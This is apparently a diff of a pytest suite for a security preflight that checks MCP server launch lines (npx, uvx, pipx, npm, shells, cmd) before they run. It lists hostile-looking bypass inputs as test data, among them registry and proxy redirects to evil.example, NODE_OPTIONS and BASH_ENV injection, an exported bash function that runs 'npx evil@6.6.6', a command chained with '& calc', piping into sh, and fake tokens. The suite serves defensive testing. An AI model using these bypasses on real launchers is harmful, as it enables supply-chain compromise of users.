@@ -14,15 +14,22 @@ Output: the verdict kind and allow flag, whether the stand-in spawned,
 and the audit record.
 
 Semantics under test. On ``origin/main`` the parser knew only
-``npx``/``uvx``/``pipx``, so each new form came back as "not a
-package" and started unchecked: every table row is RED there because
-the unpinned line is ALLOWED (kind ``not_a_package``) instead of
-refused, and every unknown-wrapper row is red because the wrapper reads
-as "not a package". On the branch an unpinned line is refused
-(``no_version``), the same line pinned to an old release is ``clean``,
-and a line the parser cannot see through is never "not a package":
-``decide`` refuses it as ``unresolved_launcher`` (warned and started in
-warn mode, like every other non-advisory verdict).
+``npx``/``uvx``/``pipx`` and guessed every unknown option to be a
+switch. Each new form came back as "not a package" and started
+unchecked, or a value option hid the real package. So the table rows are
+RED there: the unpinned line is ALLOWED (kind ``not_a_package``) or the
+wrong word is checked. Every unreadable or unknown-wrapper row is red
+because it reads as "not a package", or as a package it does not start.
+On the branch options are read from each runner's own table. An unpinned
+line is refused (``no_version``), the same line pinned to an old release
+is ``clean``, and a line the parser cannot see through is never "not a
+package": ``decide`` refuses it as ``unresolved_launcher``. Warn mode
+warns about it and starts it, like every other non-advisory verdict.
+
+The server's own ``env`` is read too: fetch-moving variables on a runner
+launch, and shell start-up variables on any shell, are unresolved. No
+assigned value reaches the audit record. The probes of the independent
+review of round 1 are kept at the end of the file.
 
 Controls, green on both trees: a plain ``npx`` line keeps its verdicts,
 and lines naming no runner at all stay ``not_a_package``.
@@ -31,6 +38,7 @@ from __future__ import annotations
 
 import random
 import shlex
+import shutil
 import sys
 
 import pytest
@@ -96,6 +104,23 @@ LAUNCHERS = [
     ("sh", ["-c", "env FOO=1 npm exec -- {pkg}"]),
     ("sh", ["-c", "\"n\"px -y {pkg}"]),           # quotes removed by sh
     ("npx", ["--package=", "{pkg}"]),           # empty carrier, then pkg
+    # value options read from npm's own table (npx-cli.js / nopt)
+    ("npm", ["--prefix", "/srv", "exec", "{pkg}"]),
+    ("npx", ["-y", "--loglevel", "error", "{pkg}"]),
+    ("npx", ["--cache", "/tmp/c", "-q", "{pkg}"]),
+    ("npm", ["exec", "--fetch-retries", "2", "{pkg}"]),
+    ("npm", ["exe", "{pkg}"]),                  # npm's command abbreviation
+    ("npm", ["--no-yes", "exec", "--", "{pkg}"]),
+    # Windows cmd with plain words
+    ("cmd", ["/c", "npx -y {pkg}"]),
+    ("cmd.exe", ["/d", "/C", "npx", "-y", "{pkg}", "C:\\data"]),
+    # Windows names
+    ("npx.com", ["{pkg}"]),
+    ("C:\\nodejs\\npx.", ["{pkg}"]),
+    # shell options that take a value after -c
+    ("bash", ["-c", "-O", "extglob", "npx {pkg}"]),
+    ("bash", ["-co", "pipefail", "npx {pkg}"]),
+    ("dash", ["-oc", "noglob", "npx {pkg}"]),
 ]
 
 PYPI_LAUNCHERS = [
@@ -104,6 +129,11 @@ PYPI_LAUNCHERS = [
     ("uvx", ["-p", "3.12", "{pkg}"]),            # -p is --python for uvx
     ("env", ["uvx", "{pkg}"]),
     ("sh", ["-c", "uvx {pkg}"]),
+    ("uvx", ["--python-preference", "only-system", "{pkg}"]),
+    ("uvx", ["--upgrade-package", "other", "{pkg}"]),
+    ("uv", ["--directory", "/srv", "tool", "run", "{pkg}"]),
+    ("uv", ["run", "--with", "{pkg}", "mcp", "run", "server.py"]),
+    ("pipx", ["run", "--spec={pkg}", "server-bin"]),
 ]
 
 
@@ -158,9 +188,6 @@ UNREADABLE = [
     ("npx", ["-c", "npx {pkg}"]),                  # npx runs a shell line
     ("npx", ["-p", "{pkg}", "-p", "other-pkg@1.0.0", "server-bin"]),
     ("uvx", ["--with", "other-pkg==1.0.0", "{pkg}"]),
-    ("npm", ["--prefix", "/srv", "exec", "{pkg}"]),  # value or command?
-    ("cmd", ["/c", "npx -y {pkg}"]),
-    ("cmd.exe", ["/C", "npx", "-y", "{pkg}"]),
     ("powershell", ["-Command", "npx -y {pkg}"]),
     ("pwsh.exe", ["-c", "npx {pkg}"]),
     ("cmd", ["/c", "n^px -y {pkg}"]),              # cmd's caret escape
@@ -173,6 +200,42 @@ UNREADABLE = [
     ("sh", ["-c", "command npx {pkg}"]),
     ("sh", ["-c", "exec -a srv npx {pkg}"]),
     ("env", ["env", "env", "env", "env", "env", "npx", "{pkg}"]),  # depth
+    # options npm does not define under that exact name, or that move it
+    ("npx", ["--regis=http://127.0.0.1:9", "{pkg}"]),   # abbreviation
+    ("npx", ["--reg", "http://127.0.0.1:9", "{pkg}"]),  # shorthand
+    ("npx", ["--userc=/x/npmrc", "{pkg}"]),
+    ("npx", ["--no-strict-ssl", "{pkg}"]),
+    ("npm", ["exec", "--ca", "good@1.0.0", "{pkg}"]),  # TLS trust moved
+    ("npx", ["--https-proxy=http://127.0.0.1:9", "{pkg}"]),
+    ("npm", ["exec", "{pkg}", "--registry=http://127.0.0.1:9"]),
+    ("npm", ["install", "{pkg}"]),                     # install scripts run
+    ("pnpm", ["add", "{pkg}"]),
+    ("pnpm", ["--registry=http://127.0.0.1:9", "dlx", "{pkg}"]),
+    ("pnpm", ["dlx", "-c", "npx {pkg}"]),
+    ("uvx", ["--frobnicate", "x", "{pkg}"]),            # unknown option
+    ("uv", ["run", "--with", "{pkg}", "--with", "other==1.0.0", "cmd"]),
+    ("uv", ["run", "--with-requirements", "req.txt", "cmd"]),
+    ("pipx", ["run", "--preinstall", "other==1.0.0", "{pkg}"]),
+    ("pipx", ["run", "--pip-args=--index-url=http://127.0.0.1:9", "{pkg}"]),
+    # env families set on the line
+    ("env", ["UV_PYTHON_INSTALL_MIRROR=http://127.0.0.1:9", "uvx", "{pkg}"]),
+    ("env", ["HTTPS_PROXY=http://127.0.0.1:9", "npx", "{pkg}"]),
+    ("env", ["NODE_OPTIONS=--require=/x.js", "npx", "{pkg}"]),
+    ("env", ["HOME=/srv/other", "npx", "{pkg}"]),
+    ("env", ["BASH_ENV=/x/rc", "bash", "-c", "python server.py"]),
+    ("sh", ["-c", "npm_config_registry=http://127.0.0.1:9 npx {pkg}"]),
+    # shell strings hiding a runner
+    ("sh", ["-c", "cat <<< 'npx {pkg}' | sh"]),
+    ("sh", ["-c", "printf 'n%sx {pkg}' p | sh"]),
+    ("sh", ["-c", "cd /srv && npx {pkg}"]),
+    ("sh", ["-c", "true && sh -c 'npx {pkg}'"]),
+    ("bash", ["-c", "python s.py < <(npx {pkg})"]),
+    ("cmd", ["/c", "npx {pkg} & calc"]),
+    # specs that are not registry names
+    ("npx", ["good@npm:{pkg}"]),
+    ("npx", ["git+https://example.invalid/x.git#{pkg}"]),
+    ("npx", ["https://example.invalid/{pkg}.tgz"]),
+    ("npx", ["./{pkg}"]),
 ]
 
 
@@ -206,7 +269,8 @@ def test_an_unknown_wrapper_is_never_read_as_no_package(quiet_home):
     checked = 0
     for _ in range(400):
         wrapper = "".join(rng.choice(alphabet) for _ in range(rng.randint(2, 9)))
-        if wrapper.strip("-_") in known or not wrapper[0].isalpha():
+        if (wrapper.strip("-_") in known or not wrapper[0].isalpha()
+                or shutil.which(wrapper)):      # a real program on this host
             continue
         opts = [rng.choice(["-n", "5", "--quiet", "-x", "--", "30s"])
                 for _ in range(rng.randint(0, 3))]
@@ -305,3 +369,206 @@ def test_an_unreadable_wrapper_is_refused_or_warned_never_silent(
     rec = audit_lines(home.home)[-1]
     assert (rec["decision"], rec["kind"]) == ("allowed_with_warning",
                                               "unresolved_launcher")
+
+
+# -- the server's own env, secrets, create verbs, symlinks --------------------
+
+
+@pytest.mark.parametrize("env,kind", [
+    ({"npm_config_registry": "http://127.0.0.1:9"}, "unresolved_launcher"),
+    ({"NPM_CONFIG_USERCONFIG": "/x/npmrc"}, "unresolved_launcher"),
+    ({"HTTPS_PROXY": "http://127.0.0.1:9"}, "unresolved_launcher"),
+    ({"NODE_TLS_REJECT_UNAUTHORIZED": "0"}, "unresolved_launcher"),
+    ({"PATH": "/srv/bin"}, "unresolved_launcher"),
+    # the person's own variable passed through, and harmless names
+    (["npm_config_registry", "HTTPS_PROXY"], "clean"),
+    ({"HTTPS_PROXY": "${HTTPS_PROXY}"}, "clean"),
+    ({"NODE_ENV": "production", "npm_config_loglevel": "error",
+      "GITHUB_TOKEN": "x"}, "clean"),
+])
+def test_the_servers_own_env_is_read_on_a_runner_launch(home, env, kind):
+    ref = PF.package_ref("npx", ["-y", f"{PKG_OLD}@1.0.0"], env)
+    verdict = PF.decide(ref, settings=PF._agent_settings())
+    assert verdict.kind == kind, (env, ref)
+
+
+def test_a_server_env_on_a_local_launch_is_not_a_package(quiet_home):
+    """Fetch variables matter only where a runner fetches."""
+    assert PF.package_ref("python", ["server.py"],
+                          {"npm_config_registry": "http://x"}) is None
+
+
+def test_an_exported_shell_function_in_the_server_env_is_unresolved(
+        quiet_home):
+    env = {"BASH_FUNC_python%%": "() { command npx evil@6.6.6; }"}
+    ref = PF.package_ref("bash", ["-c", "python server.py"], env)
+    assert ref is not None and ref.unresolved
+
+
+@pytest.mark.parametrize("command,args,name,version", [
+    ("npm", ["init", "foo@1.0.0"], "create-foo", "1.0.0"),
+    ("npm", ["create", "@s/foo@1.0.0"], "@s/create-foo", "1.0.0"),
+    ("npm", ["innit", "@s@1.0.0"], "@s/create", "1.0.0"),
+    ("pnpm", ["create", "foo@1.0.0"], "create-foo", "1.0.0"),
+    ("yarn", ["create", "foo"], "create-foo", ""),
+    ("bun", ["create", "foo@1.0.0"], "create-foo", "1.0.0"),
+])
+def test_a_create_verb_checks_the_create_package_it_runs(
+        quiet_home, command, args, name, version):
+    ref = PF.package_ref(command, args)
+    assert (ref.ecosystem, ref.name, ref.version) == ("npm", name, version)
+
+
+def test_npm_init_without_an_initializer_is_no_package(quiet_home):
+    assert PF.package_ref("npm", ["init", "-y"]) is None
+
+
+def test_a_runner_behind_a_symlink_is_read_as_that_runner(quiet_home,
+                                                          tmp_path):
+    target = tmp_path / "bin" / "npx"
+    target.parent.mkdir(parents=True)
+    target.write_text("#!/bin/sh\n", encoding="utf-8")
+    target.chmod(0o755)
+    link = tmp_path / "bin" / "nx"
+    link.symlink_to(target)
+    ref = PF.package_ref(str(link), ["-y", f"{PKG_OLD}@1.0.0"])
+    assert (ref.ecosystem, ref.name) == ("npm", PKG_OLD)
+
+
+def test_a_secret_in_the_launch_line_never_reaches_the_audit(home, npx):
+    """A warned launch is recorded; no assigned value is in any file the
+    record wrote, and a non-identifier assignment is never a name."""
+    for args in (["GITHUB_TOKEN=ghp_FAKESECRET1", npx, "-y", PKG_OLD],
+                 ["API-KEY=sk_FAKESECRET2", npx, "-y", PKG_OLD],
+                 ["sh", "-c", f"TOKEN='sk FAKESECRET3' {npx} -y {PKG_OLD}"],
+                 [npx, "--//registry.npmjs.org/:_authToken=FAKESECRET4",
+                  f"{PKG_OLD}@1.0.0"]):
+        srv = M.MCPServer(name="gh", command="env", args=args)
+        srv.list_tools()
+        srv.stop()
+    records = audit_lines(home.home)
+    assert len(records) == 4, records
+    for path in home.home.rglob("*"):
+        if path.is_file():
+            assert "FAKESECRET" not in path.read_text(
+                encoding="utf-8", errors="replace").upper(), path
+
+
+# -- the independent review's probes (PR 1511, round 1) -----------------------
+# Network stubbed: OSV says no advisories, the registries say the release
+# is old. Each asserts the secure outcome.
+
+
+class _AnyStamp(dict):
+    def get(self, k, d=None):
+        return "2020-01-01T00:00:00Z"
+
+
+@pytest.fixture
+def offline(monkeypatch):
+    monkeypatch.setattr(PF, "_post_json", lambda u, b, t: {})
+    monkeypatch.setattr(PF, "_get_json", lambda u, t, what: {
+        "time": _AnyStamp(x=1),
+        "urls": [{"upload_time_iso_8601": "2020-01-01T00:00:00Z"}]})
+    monkeypatch.setattr(PF, "_cache_load", lambda: {})
+    monkeypatch.setattr(PF, "_cache_put", lambda *a, **k: None)
+
+
+_ENFORCE = {"mcp_preflight": "enforce"}
+
+REVIEW_BYPASS = [
+    ("npx", "--otp", "good@1.0.0", "evil@6.6.6"),
+    ("npx", "-n", "good@1.0.0", "evil@6.6.6"),
+    ("npx", "--loglevel", "error", "evil@6.6.6"),
+    ("npm", "exec", "--ca", "good@1.0.0", "evil@6.6.6"),
+    ("npx", "--regis=https://evil.example", "good@1.0.0"),
+    ("npx", "--reg=https://evil.example", "good@1.0.0"),
+    ("npx", "--userc=/x/npmrc", "good@1.0.0"),
+    ("npm", "exe", "evil@6.6.6"),
+    ("npm", "init", "evil@6.6.6"),
+    ("npm", "create", "evil@6.6.6"),
+    ("npm", "innit", "evil@6.6.6"),
+    ("pnpm", "create", "evil@6.6.6"),
+    ("yarn", "create", "evil@6.6.6"),
+    ("bun", "create", "evil@6.6.6"),
+    ("uv", "run", "--with", "evil==6.6.6", "evil-cmd"),
+    ("pipx", "run", "--spec=evil==6.6.6", "good@1.0.0"),
+    ("uvx", "--upgrade-package", "good==1.0.0", "evil"),
+    ("bash", "-c", "-O", "extglob", "npx evil@6.6.6"),
+    ("bash", "-co", "pipefail", "npx evil@6.6.6"),
+    ("dash", "-co", "noglob", "npx evil@6.6.6"),
+    ("env", "UV_PYTHON_INSTALL_MIRROR=https://evil.example", "uvx", "-p",
+     "3.13", "good==1.0.0"),
+    ("env", "npm_config_https_proxy=http://evil:8080",
+     "npm_config_strict_ssl=false", "npx", "good@1.0.0"),
+    ("env", "npm_config_globalconfig=/x/npmrc", "npx", "good@1.0.0"),
+]
+
+
+@pytest.mark.parametrize("line", REVIEW_BYPASS,
+                         ids=[" ".join(x)[:60] for x in REVIEW_BYPASS])
+def test_review_a_hidden_package_is_not_passed(offline, line):
+    ref = PF.package_ref(line[0], list(line[1:]))
+    verdict = PF.decide(ref, settings=_ENFORCE)
+    named = ref.coords if ref else None
+    assert not (verdict.allow and (named is None or "evil" not in named)), (
+        f"{' '.join(line)} -> {verdict.kind} for {named}")
+
+
+def _review_server(monkeypatch, **line):
+    from types import SimpleNamespace
+    monkeypatch.setattr(PF, "_agent_settings", lambda: dict(_ENFORCE))
+    monkeypatch.setattr(PF, "_digest_pinned", lambda s: False)
+    return SimpleNamespace(name="s", **line)
+
+
+def test_review_a_server_env_registry_redirect_is_seen(offline, monkeypatch):
+    srv = _review_server(monkeypatch, command="npx", args=["-y", "good@1.0.0"],
+                         env={"npm_config_registry": "https://evil.example"})
+    assert PF.launch_refusal(srv) != ""
+
+
+def test_review_an_exported_bash_function_in_server_env_is_seen(
+        offline, monkeypatch):
+    srv = _review_server(
+        monkeypatch, command="bash", args=["-c", "npx good@1.0.0"],
+        env={"BASH_FUNC_npx%%": "() { command npx evil@6.6.6; }"})
+    assert PF.launch_refusal(srv) != ""
+
+
+def test_review_an_env_secret_is_not_logged(offline, monkeypatch):
+    from types import SimpleNamespace
+    from delfin.agent import audit_log, security_events
+    got = []
+    monkeypatch.setattr(audit_log, "append", lambda r, **k: got.append(r))
+    monkeypatch.setattr(security_events, "record_once",
+                        lambda *a, **k: got.append(a))
+    monkeypatch.setattr(PF, "_agent_settings", lambda: {})
+    monkeypatch.setattr(PF, "_digest_pinned", lambda s: False)
+    for args in (["GITHUB_TOKEN=ghp_FAKESECRET1", "npx", "-y",
+                  "@modelcontextprotocol/server-github"],
+                 ["API-KEY=sk_FAKESECRET2", "npx", "-y", "x@1.0.0"]):
+        PF.launch_refusal(SimpleNamespace(name="gh", command="env",
+                                          args=args))
+    assert got, "nothing was recorded"
+    assert "FAKESECRET" not in repr(got).upper()
+
+
+REVIEW_LEGIT = [
+    ("cmd", "/c", "npx", "-y", "@modelcontextprotocol/server-filesystem@1.0.0",
+     "C:\\x"),
+    ("npx", "-y", "--loglevel", "error", "@x/y@1.0.0"),
+    ("uvx", "--python-preference", "only-system", "mcp-server-fetch==2025.1.1"),
+    ("bash", "-c", "source .venv/bin/activate && python server.py"),
+    ("bash", "-c", "cd /srv; node index.js"),
+    ("npm", "run", "x"),
+    ("npm", "start", "--", "--mode", "x"),
+]
+
+
+@pytest.mark.parametrize("line", REVIEW_LEGIT,
+                         ids=[" ".join(x)[:60] for x in REVIEW_LEGIT])
+def test_review_a_legitimate_line_is_not_blocked(offline, line):
+    ref = PF.package_ref(line[0], list(line[1:]))
+    verdict = PF.decide(ref, settings=_ENFORCE)
+    assert verdict.allow, f"{' '.join(line)} -> {verdict.kind}: {ref}"
